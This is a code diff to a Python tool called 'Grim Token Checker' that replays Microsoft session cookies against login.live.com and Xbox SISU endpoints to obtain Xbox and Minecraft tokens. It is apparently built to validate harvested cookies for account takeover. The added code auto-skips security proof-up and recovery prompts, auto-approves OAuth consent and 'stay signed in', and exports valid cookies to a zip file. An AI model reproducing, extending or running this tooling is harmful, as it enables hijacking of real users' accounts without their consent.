@@ -39,9 +39,9 @@ import flet as ft
 
 # ===================== CONFIGURATION =====================
 APP_TITLE = "Grim Token Checker"
-APP_SUBTITLE = "v7.7 Token × Cookie"
-APP_VERSION = "7.7.0"
-APP_BUILD_NUMBER = 18
+APP_SUBTITLE = "v7.8 Token × Cookie"
+APP_VERSION = "7.8.0"
+APP_BUILD_NUMBER = 20
 
 OWNER_NAME = "Baba Totka"
 OWNER_DISCORD_USER = "godx_totka"
@@ -1532,6 +1532,8 @@ def parse_netscape_cookies(raw_text):
             dom = dom.strip()
             name_s = name_s.strip()
             val_s = val_s.strip()
+            if len(val_s) >= 2 and val_s[0] == '"' and val_s[-1] == '"':
+                val_s = val_s[1:-1].strip()
             if not dom or not name_s:
                 continue
             try:
@@ -1656,7 +1658,7 @@ class _HopCookieJar:
                 cpath = c["path"] or "/"
                 if cpath == "/" or path.startswith(cpath):
                     chosen[c["name"]] = c["value"]
-        return "; ".join(f"{k}={v}" for k, v in chosen.items())
+        return "; ".join(f"{k}={v}" for k, v in chosen.items() if v != "")
 
     def absorb(self, url, headers):
         if not headers:
@@ -1674,12 +1676,20 @@ class _HopCookieJar:
             name, val = name.strip(), val.strip()
             dom = host
             path = "/"
+            expired = False
             for attr in parts[1:]:
                 al = attr.lower()
                 if al.startswith("domain="):
                     dom = attr.split("=", 1)[1].strip().lower()
                 elif al.startswith("path="):
                     path = attr.split("=", 1)[1].strip() or "/"
+                elif al.startswith("max-age=0") or al.startswith("max-age=-"):
+                    expired = True
+                elif al.startswith("expires=") and ("1970" in al or "1999" in al):
+                    expired = True
+            if expired or (val == "" and any(a.lower().startswith(("expires=", "max-age=")) for a in parts[1:])):
+                self.items = [c for c in self.items if not (c["name"] == name and c["domain"].lstrip(".") == dom.lstrip("."))]
+                continue
             replaced = False
             for c in self.items:
                 if c["name"] == name and c["domain"].lstrip(".") == dom.lstrip("."):
@@ -1833,6 +1843,59 @@ def _extract_http200_next_step(body, current_url):
             fields[mn.group(1)] = (mv.group(1) if mv else "").replace("&amp;", "&")
         if fields:
             return "FORM_POST", (action_url, fields)
+
+    # 3b. Modern Microsoft login.live.com JS ServerData / $Config handling
+    m_post = re.search(r'"urlPost"\s*:\s*"([^"]+)"', body)
+    m_ppft = re.search(r'name=\?"PPFT\?"[^>]*value=\?"([^"\]+)', body)
+    if not m_ppft:
+        m_ppft = re.search(r'"sFT"\s*:\s*"([^"]+)"', body)
+    m_pgid = re.search(r'"pgid"\s*:\s*"([^"]+)"', body)
+    pgid_val = (m_pgid.group(1) if m_pgid else "").lower()
+
+    # Auto-follow explicit redirect URLs in ServerData
+    m_redir = re.search(r'"(?:urlRedirect|sRedirectUrl|urlContinue)"\s*:\s*"(https?://[^"]+)"', body)
+    if m_redir:
+        u = m_redir.group(1).replace("\\/", "/").replace("\\u0026", "&").replace("&amp;", "&")
+        if "login.live.com/err" not in u.lower():
+            return "REDIRECT", u
+
+    # Auto-skip interrupt / proof-up reminder if urlSkip is provided
+    m_skip = re.search(r'"urlSkip"\s*:\s*"(https?://[^"]+)"', body)
+    if m_skip and ("interrupt" in pgid_val or "proof" in pgid_val or "recover" in pgid_val):
+        u = m_skip.group(1).replace("\\/", "/").replace("\\u0026", "&").replace("&amp;", "&")
+        return "REDIRECT", u
+
+    # Auto-accept KMSI ("Stay signed in?")
+    if m_post and m_ppft and ("kmsi" in pgid_val or "kmsi" in body.lower() or "dontshowagain" in body.lower()):
+        post_u = m_post.group(1).replace("\\/", "/").replace("\\u0026", "&").replace("&amp;", "&")
+        m_ctx = re.search(r'"sCtx"\s*:\s*"([^"]+)"', body)
+        m_req = re.search(r'"hpgrequestid"\s*:\s*"([^"]+)"', body, re.I)
+        m_can = re.search(r'"canary"\s*:\s*"([^"]+)"', body)
+        fields = {"LoginOptions": "1", "type": "28", "PPFT": m_ppft.group(1), "DontShowAgain": "true"}
+        if m_ctx:
+            fields["ctx"] = m_ctx.group(1)
+        if m_req:
+            fields["hpgrequestid"] = m_req.group(1)
+        if m_can:
+            fields["canary"] = m_can.group(1)
+        return "FORM_POST", (urllib.parse.urljoin(current_url, post_u), fields)
+
+    # Auto-approve Xbox/Minecraft OAuth Consent page
+    if m_post and ("consent" in pgid_val or "ucaction" in body.lower()):
+        post_u = m_post.group(1).replace("\\/", "/").replace("\\u0026", "&").replace("&amp;", "&")
+        fields = {"ucaction": "Yes"}
+        if m_ppft:
+            fields["PPFT"] = m_ppft.group(1)
+        for fn in ("canary", "ipt", "pprid", "uaid", "client_id", "scope", "redirect_uri"):
+            mf = re.search(rf'"{fn}"\s*:\s*"([^"]+)"', body)
+            if mf:
+                fields[fn] = mf.group(1).replace("\\/", "/").replace("\\u0026", "&")
+        return "FORM_POST", (urllib.parse.urljoin(current_url, post_u), fields)
+
+    # Surface Microsoft's exact ServerData error text if present
+    m_err = re.search(r'"sErrTxt"\s*:\s*"([^"]+)"', body)
+    if m_err and m_err.group(1).strip():
+        return "NONE", f"Microsoft rejected cookie: {m_err.group(1).strip()[:120]}"
 
     # 4. Diagnose why Microsoft stopped at HTTP 200
     low = body.lower()
@@ -1991,35 +2054,122 @@ def _run_sisu_pass(jar, strip_nopa=True):
     raise LoginError("Redirect chain exceeded maximum depth (14).")
 
 
+def _run_direct_oauth_rps(jar, client_id):
+    """Direct login.live.com OAuth2 RPS flow -> Xbox Live -> Minecraft XSTS."""
+    ua = COOKIE_FIREFOX_UA
+    current_url = (
+        f"https://login.live.com/oauth20_authorize.srf"
+        f"?client_id={client_id}"
+        f"&response_type=token"
+        f"&scope=service::user.auth.xboxlive.com::MBI_SSL"
+        f"&redirect_uri=https://login.live.com/oauth20_desktop.srf"
+        f"&display=touch&locale=en"
+    )
+    method = "GET"
+    post_data = None
+    referer = "https://login.live.com/"
+    for step in range(1, 12):
+        m_rps = re.search(r"[#?&]access_token=([^&]+)", current_url)
+        if m_rps:
+            return _exchange_rps_to_mc_xsts(urllib.parse.unquote(m_rps.group(1)))
+        parsed_cur = urllib.parse.urlparse(current_url)
+        hdrs = {
+            "User-Agent": ua,
+            "Accept": "text/html,application/xhtml+xml,application/xml;q=0.9,*/*;q=0.8",
+            "Accept-Language": "en-US,en;q=0.9",
+            "Referer": referer,
+        }
+        ck_hdr = jar.header_for(current_url)
+        if ck_hdr:
+            hdrs["Cookie"] = ck_hdr
+        if method == "POST":
+            hdrs["Content-Type"] = "application/x-www-form-urlencoded"
+            hdrs["Origin"] = f"{parsed_cur.scheme}://{parsed_cur.netloc}"
+        st_i, hdr_i, body_i = _no_redirect_request(current_url, headers=hdrs, method=method, data=post_data)
+        jar.absorb(current_url, hdr_i)
+        referer = current_url
+        method = "GET"
+        post_data = None
+        if st_i in (301, 302, 303, 307, 308):
+            next_loc = hdr_i.get("Location") if hdr_i else ""
+            if not next_loc:
+                raise LoginError(f"OAuth redirect broken at step {step}.")
+            current_url = urllib.parse.urljoin(current_url, next_loc)
+            continue
+        if st_i == 200:
+            act_type, payload = _extract_http200_next_step(body_i, current_url)
+            if act_type == "TOKEN_FRAG":
+                return decode_xbox_fragment(payload)
+            if act_type == "RPS_TOKEN":
+                return _exchange_rps_to_mc_xsts(payload)
+            if act_type == "REDIRECT":
+                current_url = payload
+                continue
+            if act_type == "FORM_POST":
+                act_url, fields = payload
+                current_url = act_url
+                method = "POST"
+                post_data = urllib.parse.urlencode(fields).encode("utf-8")
+                continue
+            raise LoginError(payload)
+        raise LoginError(f"OAuth stopped at step {step} (HTTP {st_i}).")
+    raise LoginError("OAuth redirect chain exceeded max depth.")
+
+
 def cookie_xbox_auth(msauth_cookie, all_cookies=None):
-    """2-pass SISU Xbox Auth:
-      Pass 1: Clean __Host-MSAAUTHP + hop Set-Cookie jar (exact mcchecker flow + HTTP 200 form/JS handling).
-      Pass 2: Full Netscape cookie jar (WLSSC, SDIDC, MSPPre, __Host-MSAAUTHP, etc.) fallback.
+    """Multi-pass Microsoft Cookie -> Xbox Live -> Minecraft XSTS engine:
+      Pass 1: Clean auth-only cookies (strips stale MSPRequ/OParams/uaid) via SISU.
+      Pass 2: Direct login.live.com OAuth2 RPS (Minecraft Launcher + Xbox client IDs).
+      Pass 3: Full Netscape jar via SISU (strip_nopa=True and False).
     """
     last_err = None
+    _STALE_NAMES = {"msprequ", "oparams", "uaid", "nap", "anon"}
+    _AUTH_NAMES = {
+        "__host-msaauthp", "__host-msaauth", "wlssc", "mspauth",
+        "mspsec", "mspprof", "msppre", "jsh", "jshp", "sdidc", "mspok",
+    }
 
-    # Pass 1: __Host-MSAAUTHP only (seeded for login.live.com & sisu.xboxlive.com)
-    seed_1 = [
+    clean_seed = [
         {"domain": "login.live.com", "path": "/", "name": "__Host-MSAAUTHP", "value": msauth_cookie},
         {"domain": "sisu.xboxlive.com", "path": "/", "name": "__Host-MSAAUTHP", "value": msauth_cookie},
     ]
+    auth_only_seed = list(clean_seed)
+    filtered_all = []
+    if all_cookies:
+        for c in all_cookies:
+            nl = (c.get("name") or "").lower()
+            if nl in _AUTH_NAMES and nl != "__host-msaauthp":
+                auth_only_seed.append(c)
+            if nl not in _STALE_NAMES:
+                filtered_all.append(c)
+
+    # Pass 1: __Host-MSAAUTHP only via SISU
     try:
-        return _run_sisu_pass(_HopCookieJar(seed_1), strip_nopa=True)
+        return _run_sisu_pass(_HopCookieJar(clean_seed), strip_nopa=True)
     except LoginError as err1:
         last_err = err1
 
-    # Pass 2: Full Netscape cookie jar (all cookies from file) + strip_nopa=True
-    if all_cookies:
+    # Pass 2: Clean auth-only cookies via SISU
+    if len(auth_only_seed) > len(clean_seed):
         try:
-            return _run_sisu_pass(_HopCookieJar(all_cookies), strip_nopa=True)
+            return _run_sisu_pass(_HopCookieJar(auth_only_seed), strip_nopa=True)
         except LoginError as err2:
             last_err = err2
 
-        # Pass 3: Full Netscape cookie jar with nopa preserved
+    # Pass 3: Direct OAuth RPS fallback (Minecraft Launcher & Xbox App client IDs)
+    for cid in ("00000000402b5328", "000000004C12AE6F"):
         try:
-            return _run_sisu_pass(_HopCookieJar(all_cookies), strip_nopa=False)
-        except LoginError as err3:
-            last_err = err3
+            return _run_direct_oauth_rps(_HopCookieJar(auth_only_seed), cid)
+        except LoginError as err_rps:
+            last_err = err_rps
+
+    # Pass 4: Filtered full Netscape jar via SISU
+    if filtered_all:
+        for sn in (True, False):
+            try:
+                return _run_sisu_pass(_HopCookieJar(filtered_all), strip_nopa=sn)
+            except LoginError as err4:
+                last_err = err4
 
     raise last_err or LoginError("Cookie authentication failed.")
 
@@ -2133,7 +2283,7 @@ def export_valid_cookies_zip(results_list, filename="valid_cookies.zip"):
             with zipfile.ZipFile(out_path, "w", zipfile.ZIP_DEFLATED) as zf:
                 seen_names = set()
                 for idx, h in enumerate(hits, 1):
-                    base = _sanitize_filename(h.get("name") or f"cookie_{idx}")
+                    base = re.sub(r"[^A-Za-z0-9_.-]+", "_", (h.get("name") or f"cookie_{idx}").strip()) or f"cookie_{idx}"
                     fn = f"{base}.txt"
                     if fn in seen_names:
                         fn = f"{base}_{idx}.txt"
@@ -4807,7 +4957,7 @@ def main(page: ft.Page):
                         [
                             ft.Text("CV2 Panel • [username-token.txt] + capes.txt", size=11, color=th["text_muted"]),
                             wh_input,
-                cookie_wh_input,
+                            cookie_wh_input,
                             wh_sw,
                             tok_file_sw,
                             multi_each_sw,
